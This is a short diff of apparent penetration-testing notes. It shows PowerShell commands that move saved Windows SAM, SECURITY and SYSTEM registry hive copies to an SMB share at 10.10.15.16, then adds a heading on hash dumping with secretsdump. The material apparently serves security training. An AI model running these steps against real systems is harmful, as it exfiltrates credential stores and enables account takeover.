@@ -36,9 +36,13 @@ sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support 
 #### 2) Move the hive copies to the share
 ```powershell
 C:\> move sam.save \\10.10.15.16\CompData
-        1 file(s) moved.
 
 C:\> move security.save \\10.10.15.16\CompData
 
 C:\> move system.save \\10.10.15.16\CompData
 ```
+- Shares should then be in the local machine machine as a `.save` file
+
+---
+
+## Hash dumping with `secretsdump`
